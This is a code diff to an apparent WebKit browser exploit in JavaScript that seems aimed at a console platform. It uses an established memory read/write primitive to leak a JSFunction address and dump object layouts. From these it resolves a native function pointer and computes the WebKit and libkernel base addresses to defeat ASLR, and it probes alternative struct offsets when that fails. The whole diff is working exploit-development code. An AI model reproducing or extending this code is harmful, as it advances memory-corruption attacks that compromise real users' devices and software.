@@ -1,5 +1,5 @@
 import { establishPrimitive } from "./core2.js";
-import { installWindowP } from "./mem2.js";
+import { installWindowP, readInto } from "./mem2.js";
 import { int64 } from "./int642.js";
 import { offsetsFor } from "./offsets2.js";
 
@@ -323,7 +323,7 @@ function makeRpc(worker) {
 
         await new Promise(function (r) { setTimeout(r, 0); });
         const carrier = await establishPrimitive({
-            maxAttempts: 3,
+            maxAttempts: 5,
 
             onEvent: function (tag, detail, attempt) {
                 mark(tag, (attempt != null ? '[' + attempt + '] ' : '')
@@ -335,9 +335,41 @@ function makeRpc(worker) {
         p = window.p;
         mark("PRIMITIVE-OK", "");
 
+        // --- v33: dump JSFunction and ExecutableBase struct layouts ---
         const fnAddr = p.leakval(Math.expm1);
+        mark("LEAK-EXPM1", "fnAddr=" + fnAddr);
+
+        // dump first 0x40 bytes of JSFunction object to see struct layout
+        const fnDump = new Uint8Array(0x40);
+        readInto(fnDump, fnAddr, 0x40);
+        // show as 8-byte qwords with offsets
+        let fnHex = "";
+        for (let off_ = 0; off_ < 0x40; off_ += 8) {
+            const lo = (fnDump[off_] | (fnDump[off_+1]<<8) | (fnDump[off_+2]<<16) | (fnDump[off_+3]<<24)) >>> 0;
+            const hi = (fnDump[off_+4] | (fnDump[off_+5]<<8) | (fnDump[off_+6]<<16) | (fnDump[off_+7]<<24)) >>> 0;
+            fnHex += "+0x" + off_.toString(16) + "=" + new int64(lo, hi) + " ";
+        }
+        mark("JSFUNC-DUMP", fnHex.trim());
+
+        // read m_executable at +0x18 (assumed offset)
         execAddr = p.read8(fnAddr.add32(0x18));
+        mark("EXEC-ADDR", "fnAddr+0x18=" + execAddr);
+
+        // dump first 0x40 bytes of ExecutableBase to find native fn pointer
+        const execDump = new Uint8Array(0x40);
+        readInto(execDump, execAddr, 0x40);
+        let execHex = "";
+        for (let off_ = 0; off_ < 0x40; off_ += 8) {
+            const lo = (execDump[off_] | (execDump[off_+1]<<8) | (execDump[off_+2]<<16) | (execDump[off_+3]<<24)) >>> 0;
+            const hi = (execDump[off_+4] | (execDump[off_+5]<<8) | (execDump[off_+6]<<16) | (execDump[off_+7]<<24)) >>> 0;
+            execHex += "+0x" + off_.toString(16) + "=" + new int64(lo, hi) + " ";
+        }
+        mark("EXECBASE-DUMP", execHex.trim());
+
+        // read native fn pointer at ExecutableBase + 0x28 (assumed offset)
         const nativeFn = p.read8(execAddr.add32(off.wk_JSFunction_m_function));
+        mark("NATIVE-FN", "execAddr+0x" + off.wk_JSFunction_m_function.toString(16) + "=" + nativeFn);
+
         const webkitBase = nativeFn.sub32(off.wk_expm1_builtin);
         const g = function (rva) { return webkitBase.add32(rva); };
         const libkernelBase = p.read8(g(off.wk___imp___error)).sub32(off.k__error);
@@ -347,6 +379,15 @@ function makeRpc(worker) {
             + " lk.hi=" + libkernelBase.hi + " lk.lo=0x" + libkernelBase.low.toString(16)
             + " lk.align=" + ((libkernelBase.low & 0x3fff) === 0));
         if (!plausibleBase(webkitBase) || !plausibleBase(libkernelBase)) {
+            // also try alternative offsets to suggest fixes
+            let altInfo = "";
+            for (const tryOff of [0x18, 0x20, 0x28, 0x30, 0x38]) {
+                const val = p.read8(execAddr.add32(tryOff));
+                const tryBase = val.sub32(off.wk_expm1_builtin);
+                const ok = plausibleBase(tryBase);
+                altInfo += " exec+0x" + tryOff.toString(16) + "=" + val
+                    + "(base=" + tryBase + ",ok=" + ok + ")";
+            }
             mark("BASE-FAIL", "webkit_ok=" + plausibleBase(webkitBase)
                 + " libkernel_ok=" + plausibleBase(libkernelBase)
                 + " -- fnAddr=" + fnAddr + " execAddr=" + execAddr
@@ -354,6 +395,14 @@ function makeRpc(worker) {
                 + " wk_expm1_builtin=0x" + off.wk_expm1_builtin.toString(16)
                 + " imp_error=" + p.read8(g(off.wk___imp___error))
                 + " k__error=0x" + off.k__error.toString(16));
+            mark("ALT-OFFSETS", altInfo.trim());
+            // also try alternative JSFunction m_executable offsets
+            let altFn = "";
+            for (const tryOff of [0x10, 0x18, 0x20, 0x28]) {
+                const val = p.read8(fnAddr.add32(tryOff));
+                altFn += " fn+0x" + tryOff.toString(16) + "=" + val;
+            }
+            mark("ALT-JSFUNC", altFn.trim());
             state("a base looks wrong", "bad"); return;
         }
 
